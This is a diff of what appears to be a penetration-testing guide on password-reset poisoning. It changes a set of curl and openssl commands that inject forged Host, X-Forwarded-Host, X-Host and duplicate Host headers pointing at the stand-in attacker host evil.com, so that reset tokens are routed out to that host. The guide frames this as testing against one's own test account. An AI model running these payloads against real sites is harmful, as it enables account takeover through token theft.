@@ -85,31 +85,31 @@ X-Original-URL       X-Rewrite-URL         X-Override-URL   (path-override class
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
   -H "Host: evil.com" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>"}'
+  -d '{"email":"your-test-account@target.com"}'
 
 # 1b. X-Forwarded-Host (behind reverse proxy that trusts it)
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
   -H "Host: $TARGET" \
   -H "X-Forwarded-Host: evil.com" \
-  -d "email=<EMAIL-REDACTED>"
+  -d "email=your-test-account@target.com"
 
 # 1c. Host + X-Forwarded-Host combo, and X-Host
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
   -H "Host: $TARGET" -H "X-Host: evil.com" \
-  -d "email=<EMAIL-REDACTED>"
+  -d "email=your-test-account@target.com"
 
 # 1d. Dual-Host / Host override smuggling: some stacks read the SECOND Host
-printf 'POST /forgot-password HTTP/1.1\r\nHost: %s\r\nHost: evil.com\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 33\r\nConnection: close\r\n\r\nemail=<EMAIL-REDACTED>' "$TARGET" \
+printf 'POST /forgot-password HTTP/1.1\r\nHost: %s\r\nHost: evil.com\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 33\r\nConnection: close\r\n\r\nemail=your-test-account@target.com' "$TARGET" \
   | openssl s_client -quiet -connect $TARGET:443 2>/dev/null
 
 # 1e. Absolute-URL injection: keep real Host, append attacker host so the
 #     reset link becomes https://TARGET.evil.com/... or routes the token out
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET.evil.com" -d "email=<EMAIL-REDACTED>"
+  -H "Host: $TARGET.evil.com" -d "email=your-test-account@target.com"
 
 # 1f. Trailing-port / userinfo confusion (parsers that split on : or @)
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET:<EMAIL-REDACTED>" -d "email=<EMAIL-REDACTED>"
+  -H "Host: $TARGET:1@evil.com" -d "email=your-test-account@target.com"
 ```
 
 **Confirm:** open the reset email *in your own test inbox* and read the link host. The token must
